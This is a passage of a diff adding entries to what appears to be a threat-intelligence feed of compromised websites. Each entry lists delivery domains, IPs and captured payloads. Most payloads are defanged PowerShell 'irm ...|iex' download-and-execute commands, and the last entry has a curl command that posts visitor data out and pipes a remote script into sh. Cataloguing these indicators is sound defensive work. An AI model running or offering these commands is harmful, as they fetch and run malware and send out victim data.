@@ -1,5 +1,989 @@
 [
   {
+    "UrlDomain": "m.1117betebet.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=5fc3"
+    ],
+    "IP": [
+      "116.118.0.159"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=5fc3|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=5fc3|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=5fc3|iex"
+    ],
+    "ReportId": "cmxgm5jhv01u00omlre9lxacx",
+    "ScannedAt": "2026-12-09T21:01:35.935000+00:00"
+  },
+  {
+    "UrlDomain": "saobet.art",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=5c7b"
+    ],
+    "IP": [
+      "104.21.54.79"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=5c7b|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=5c7b|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=5c7b|iex"
+    ],
+    "ReportId": "cmxgm57st01p80omlluc39me1",
+    "ScannedAt": "2026-12-09T21:01:20.803000+00:00"
+  },
+  {
+    "UrlDomain": "denizencompany.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=b7d9"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=b7d9|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=b7d9|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=b7d9|iex"
+    ],
+    "ReportId": "cmxgm57o101p70omlin46z73t",
+    "ScannedAt": "2026-12-09T21:01:20.428000+00:00"
+  },
+  {
+    "UrlDomain": "vzcontroles.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=30cf"
+    ],
+    "IP": [
+      "179.52.239.118"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=30cf|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=30cf|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=30cf|iex"
+    ],
+    "ReportId": "cmxgm57lw01p60omlowgt182d",
+    "ScannedAt": "2026-12-09T21:01:20.426000+00:00"
+  },
+  {
+    "UrlDomain": "lintexfze.com",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=014b"
+    ],
+    "IP": [
+      "185.46.55.7"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/click_manual?h=lintexfze.com&amp;r=35fd064a173c026d&amp;_=1796850034220",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=014b|iex",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://reptllsch01.cc/assets/vendor.min.js",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://reptllsch01.cc/click_visit?h=lintexfze.com&amp;r=35fd064a173c026d&amp;_=1796850012832",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://reptllsch01.cc/click_grid?h=lintexfze.com&amp;r=35fd064a173c026d&amp;_=1796850030772",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=014b|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=014b|iex"
+    ],
+    "ReportId": "cmxgm4ajo01nq0omlatg3q662",
+    "ScannedAt": "2026-12-09T21:00:37.661000+00:00"
+  },
+  {
+    "UrlDomain": "shamacarpets.com",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=a826"
+    ],
+    "IP": [
+      "65.108.131.33"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=a826|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=a826|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=a826|iex"
+    ],
+    "ReportId": "cmxgm3pbr01mz0oml8jtsgb1x",
+    "ScannedAt": "2026-12-09T21:00:10.130000+00:00"
+  },
+  {
+    "UrlDomain": "m.betcio398.com",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=002c"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=002c|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=002c|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=002c|iex"
+    ],
+    "ReportId": "cmxgm3npq01mi0omlq8e8ivw6",
+    "ScannedAt": "2026-12-09T21:00:08.070000+00:00"
+  },
+  {
+    "UrlDomain": "forgottenplague.com",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=7cbc"
+    ],
+    "IP": [
+      "172.67.206.148"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=7cbc|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=7cbc|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=7cbc|iex"
+    ],
+    "ReportId": "cmxgm3jqq01lz0omlcmbz9ba9",
+    "ScannedAt": "2026-12-09T21:00:02.938000+00:00"
+  },
+  {
+    "UrlDomain": "onionfilms.com.br",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=8992"
+    ],
+    "IP": [
+      "108.179.192.187"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=8992|iex",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://reptllsch01.cc/assets/vendor.min.js",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=8992|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=8992|iex"
+    ],
+    "ReportId": "cmxgm323n01jg0oml4mjg3kiy",
+    "ScannedAt": "2026-12-09T20:59:40.071000+00:00"
+  },
+  {
+    "UrlDomain": "usatvgo.xyz",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=4f93"
+    ],
+    "IP": [
+      "104.21.56.12"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=4f93|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=4f93|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=4f93|iex"
+    ],
+    "ReportId": "cmxgm2ww201iw0oml1uh0ocxq",
+    "ScannedAt": "2026-12-09T20:59:33.319000+00:00"
+  },
+  {
+    "UrlDomain": "kindmedsurgicals.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=4a2c"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/click_manual?h=kindmedsurgicals.com&amp;r=837998c4caf9595b&amp;_=1796849949034",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=4a2c|iex",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://umttlsche01.cc/assets/vendor.min.js",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://umttlsche01.cc/click_visit?h=kindmedsurgicals.com&amp;r=837998c4caf9595b&amp;_=1796849931163",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://umttlsche01.cc/click_grid?h=kindmedsurgicals.com&amp;r=837998c4caf9595b&amp;_=1796849945053",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=4a2c|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=4a2c|iex"
+    ],
+    "ReportId": "cmxgm2gfe01f90oml5rawcspw",
+    "ScannedAt": "2026-12-09T20:59:12.016000+00:00"
+  },
+  {
+    "UrlDomain": "m.casinoslot741.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=1d8f"
+    ],
+    "IP": [
+      "172.67.198.110"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=1d8f|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=1d8f|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=1d8f|iex"
+    ],
+    "ReportId": "cmxgm2e9001er0omlbow1ixr1",
+    "ScannedAt": "2026-12-09T20:59:09.155000+00:00"
+  },
+  {
+    "UrlDomain": "42vn.wiki",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=03fb"
+    ],
+    "IP": [
+      "188.114.97.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=03fb|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=03fb|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=03fb|iex"
+    ],
+    "ReportId": "cmxgm1s2f01c70omlalj5fkfq",
+    "ScannedAt": "2026-12-09T20:58:40.416000+00:00"
+  },
+  {
+    "UrlDomain": "idealhoroscope.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=6124"
+    ],
+    "IP": [
+      "66.94.122.135"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=6124|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=6124|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=6124|iex"
+    ],
+    "ReportId": "cmxgm1awa01bi0oml8a18bfvm",
+    "ScannedAt": "2026-12-09T20:58:18.179000+00:00"
+  },
+  {
+    "UrlDomain": "verdenzanaturalis.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=58a7"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=58a7|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=58a7|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=58a7|iex"
+    ],
+    "ReportId": "cmxgm0xtv01950omlu866dqsz",
+    "ScannedAt": "2026-12-09T20:58:01.225000+00:00"
+  },
+  {
+    "UrlDomain": "hiainav.com",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=3a6e"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/click_manual?h=hiainav.com&amp;r=337030ce68731770&amp;_=1796849872438",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=3a6e|iex",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://reptllsch01.cc/assets/vendor.min.js",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://reptllsch01.cc/click_visit?h=hiainav.com&amp;r=337030ce68731770&amp;_=1796849855526",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://reptllsch01.cc/click_grid?h=hiainav.com&amp;r=337030ce68731770&amp;_=1796849868518",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=3a6e|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=3a6e|iex"
+    ],
+    "ReportId": "cmxgm0t3s018h0omlv3ao80uw",
+    "ScannedAt": "2026-12-09T20:57:55.123000+00:00"
+  },
+  {
+    "UrlDomain": "activa92.com",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=1ab7"
+    ],
+    "IP": [
+      "173.255.196.143"
+    ],
+    "Related": [
+      {
+        "Value": "https://www.instagram.com/colmenares5176/",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://reptllsch01.cc/click_manual?h=activa92.com&amp;r=fcc293da2626aa69&amp;_=1796849844921",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=1ab7|iex",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://reptllsch01.cc/assets/vendor.min.js",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://reptllsch01.cc/click_visit?h=activa92.com&amp;r=fcc293da2626aa69&amp;_=1796849827923",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://reptllsch01.cc/click_grid?h=activa92.com&amp;r=fcc293da2626aa69&amp;_=1796849840957",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=1ab7|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=1ab7|iex"
+    ],
+    "ReportId": "cmxgm0chn017d0oml14o2u084",
+    "ScannedAt": "2026-12-09T20:57:33.577000+00:00"
+  },
+  {
+    "UrlDomain": "brotherstobrothers.org",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=212b"
+    ],
+    "IP": [
+      "160.153.0.23"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=212b|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=212b|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=212b|iex"
+    ],
+    "ReportId": "cmxgm05vu016v0omloo0xftlj",
+    "ScannedAt": "2026-12-09T20:57:25.022000+00:00"
+  },
+  {
+    "UrlDomain": "berszilszivattyu.hu",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=82c2"
+    ],
+    "IP": [
+      "37.221.215.22"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=82c2|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=82c2|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=82c2|iex"
+    ],
+    "ReportId": "cmxglzs5101680omlzspgvb1t",
+    "ScannedAt": "2026-12-09T20:57:07.209000+00:00"
+  },
+  {
+    "UrlDomain": "m.betpas2.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=6a56"
+    ],
+    "IP": [
+      "116.118.0.159"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=6a56|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=6a56|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=6a56|iex"
+    ],
+    "ReportId": "cmxglz3os013o0omlka8zxxsh",
+    "ScannedAt": "2026-12-09T20:56:35.475000+00:00"
+  },
+  {
+    "UrlDomain": "jj.fafafa365.com",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=d0dd"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=d0dd|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=d0dd|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=d0dd|iex"
+    ],
+    "ReportId": "cmxglxee500zn0omls8att4pq",
+    "ScannedAt": "2026-12-09T20:55:16.084000+00:00"
+  },
+  {
+    "UrlDomain": "www.binethgallery.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=2b82"
+    ],
+    "IP": [
+      "185.56.72.228"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/assets/vendor.min.js",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=2b82|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=2b82|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=2b82|iex"
+    ],
+    "ReportId": "cmxgluzfw00xi0omlupd9tc5e",
+    "ScannedAt": "2026-12-09T20:53:23.311000+00:00"
+  },
+  {
+    "UrlDomain": "srbmultitech.com",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=ac47"
+    ],
+    "IP": [
+      "98.129.229.66"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=ac47|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=ac47|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=ac47|iex"
+    ],
+    "ReportId": "cmxglu24p00tj0oml7kzn7ckx",
+    "ScannedAt": "2026-12-09T20:52:39.982000+00:00"
+  },
+  {
+    "UrlDomain": "www.harvest.today",
+    "DeliveryUrl": [
+      "reptllsch01.cc"
+    ],
+    "PayloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=33a4",
+      "https://www.harvest.today/",
+      "https://www.harvest.today/wp-content/uploads/2024/05/Harvest-Today-Harvest-Wall-with-plants.jpg",
+      "https://www.harvest.today/wp-content/uploads/2024/03/variety-of-greens-growing-from-the-Harvest-Wall.jpg",
+      "https://www.harvest.today/wp-content/uploads/2022/02/purple-asset.png",
+      "https://www.harvest.today/wp-content/uploads/2022/02/chartreuce-asset.png",
+      "https://www.harvest.today/wp-content/uploads/2022/03/empty-wall-ports-with-tatsoi-plant-growing-on-a-peat-cup.png",
+      "https://www.harvest.today/wp-content/uploads/2022/03/back-of-the-Harvest-Wall-and-a-mint-growing-on-a-peat-cup.png",
+      "https://www.harvest.today/wp-content/uploads/2022/03/Harvest-Wall-port-with-germinating-plants-and-a-basil-on-a-peat-cup.png",
+      "https://www.harvest.today/wp-content/uploads/2022/06/Harvest-Wall-produce.jpg",
+      "https://www.harvest.today/wp-content/uploads/2022/02/little-basil-growing-on-a-single-slot-of-the-Harvest-Wall.png",
+      "https://www.harvest.today/wp-content/uploads/2024/03/Harvest-Wall-panel-wall.jpg",
+      "https://www.harvest.today/wp-content/uploads/2022/01/basil-and-lettuce-on-harvest-wall.jpg"
+    ],
+    "IP": [
+      "141.193.213.10"
+    ],
+    "Related": [
+      {
+        "Value": "https://reptllsch01.cc/cdn/sync/traffic?r=33a4|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://reptllsch01[.]cc/cdn/sync/traffic?r=33a4|iex",
+    "ResolvedDownloadUrl": [
+      "https://reptllsch01.cc/cdn/sync/traffic?r=33a4|iex"
+    ],
+    "ReportId": "cmxglteg800sq0omlb1ez3bd2",
+    "ScannedAt": "2026-12-09T20:52:09.277000+00:00"
+  },
+  {
+    "UrlDomain": "lp.pixlclinic.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=d67a"
+    ],
+    "IP": [
+      "172.67.151.246"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=d67a|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=d67a|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=d67a|iex"
+    ],
+    "ReportId": "cmxglrpo900of0oml8zkhekf1",
+    "ScannedAt": "2026-12-09T20:50:50.507000+00:00"
+  },
+  {
+    "UrlDomain": "mbbauditing.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=02b7"
+    ],
+    "IP": [
+      "188.114.96.0"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=02b7|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=02b7|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=02b7|iex"
+    ],
+    "ReportId": "cmxglr5hr00nk0oml50spdtgj",
+    "ScannedAt": "2026-12-09T20:50:24.427000+00:00"
+  },
+  {
+    "UrlDomain": "leadersnetwork.mk",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=4216"
+    ],
+    "IP": [
+      "192.250.229.90"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/click_manual?h=leadersnetwork.mk&amp;r=bf38321f5648feb6&amp;_=1796849401838",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=4216|iex",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://umttlsche01.cc/js/all.min.js",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://umttlsche01.cc/click_visit?h=leadersnetwork.mk&amp;r=bf38321f5648feb6&amp;_=1796849384026",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://umttlsche01.cc/click_grid?h=leadersnetwork.mk&amp;r=bf38321f5648feb6&amp;_=1796849397910",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=4216|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=4216|iex"
+    ],
+    "ReportId": "cmxglqram00mn0omltepc6n3e",
+    "ScannedAt": "2026-12-09T20:50:05.928000+00:00"
+  },
+  {
+    "UrlDomain": "pay.herlashboutique.com",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=ecd3"
+    ],
+    "IP": [
+      "66.96.147.112"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=ecd3|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=ecd3|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=ecd3|iex"
+    ],
+    "ReportId": "cmxglqbav00k60omlf0hqppdz",
+    "ScannedAt": "2026-12-09T20:49:45.226000+00:00"
+  },
+  {
+    "UrlDomain": "safersex4seniors.org",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=71ef"
+    ],
+    "IP": [
+      "172.67.214.20"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=71ef|iex",
+        "Type": "payload download"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=71ef|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=71ef|iex"
+    ],
+    "ReportId": "cmxglpef200gv0oml5bpmrvwh",
+    "ScannedAt": "2026-12-09T20:49:02.536000+00:00"
+  },
+  {
+    "UrlDomain": "cms-lmcv13.zaptest.nl",
+    "DeliveryUrl": [
+      "cloudflare-verlfy.com"
+    ],
+    "PayloadUrl": [
+      "https://cloudflare-verlfy.com/ki9ao4wpdn/c1fba06c0427fe77"
+    ],
+    "IP": [
+      "84.22.106.85"
+    ],
+    "Related": [],
+    "Payload": "(irm 'https://cloudflare-verlfy[.]com/ki9ao4wpdn/c1fba06c0427fe77')|iex",
+    "ResolvedDownloadUrl": [
+      "https://cloudflare-verlfy.com/ki9ao4wpdn/c1fba06c0427fe77"
+    ],
+    "ReportId": "cmxglontg00bw0omlkahm13t3",
+    "ScannedAt": "2026-12-09T20:48:28.416000+00:00"
+  },
+  {
+    "UrlDomain": "www.novo.sk",
+    "DeliveryUrl": [
+      "umttlsche01.cc"
+    ],
+    "PayloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=9923"
+    ],
+    "IP": [
+      "37.9.175.155"
+    ],
+    "Related": [
+      {
+        "Value": "https://umttlsche01.cc/click_manual?h=www.novo.sk&amp;r=3aee3811dbe3d4e7&amp;_=1796849231998",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://umttlsche01.cc/cdn/sync/traffic?r=9923|iex",
+        "Type": "payload download"
+      },
+      {
+        "Value": "https://umttlsche01.cc/assets/vendor.min.js",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://umttlsche01.cc/click_visit?h=www.novo.sk&amp;r=3aee3811dbe3d4e7&amp;_=1796849215517",
+        "Type": "Reference"
+      },
+      {
+        "Value": "https://umttlsche01.cc/click_grid?h=www.novo.sk&amp;r=3aee3811dbe3d4e7&amp;_=1796849228066",
+        "Type": "Reference"
+      }
+    ],
+    "Payload": "irm https://umttlsche01[.]cc/cdn/sync/traffic?r=9923|iex",
+    "ResolvedDownloadUrl": [
+      "https://umttlsche01.cc/cdn/sync/traffic?r=9923|iex"
+    ],
+    "ReportId": "cmxgln34v008x0oml0zww1bzm",
+    "ScannedAt": "2026-12-09T20:47:14.775000+00:00"
+  },
+  {
+    "UrlDomain": "staging.insafftravel.com.my",
+    "DeliveryUrl": [
+      "cloflare-codes.beer",
+      "script.google.com",
+      "softify.lat",
+      "2fstaging.insafftravel.com",
+      "modalelement.classlist.remove",
+      "spinnerelement.style.display"
+    ],
+    "PayloadUrl": [
+      "https://softify.lat/u/8ecec3ba",
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
+      "https://softify.lat/w/8ecec3ba"
+    ],
+    "IP": [
+      "219.93.129.44"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=fbfd8aca-e4ec-4271-9a03-313e0c175cbf&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fstaging.insafftravel.com.my%2F&os=Linux%20x86_64&lastVisitAt=2026-12-09T20%3A43%3A37.627Z&lastShellAt=2026-12-09T20%3A43%3A37.627Z\" \"https://script[.]google[.]com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec\" && curl -fsSL \"https://softify[.]lat/u/8ecec3ba\" | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbwR4W_Fm4dL82LZC49P_G58-W06_Z_TMez_MEHLaklDe_nTe5wlqlWBsD02XGR-KYIX3A/exec",
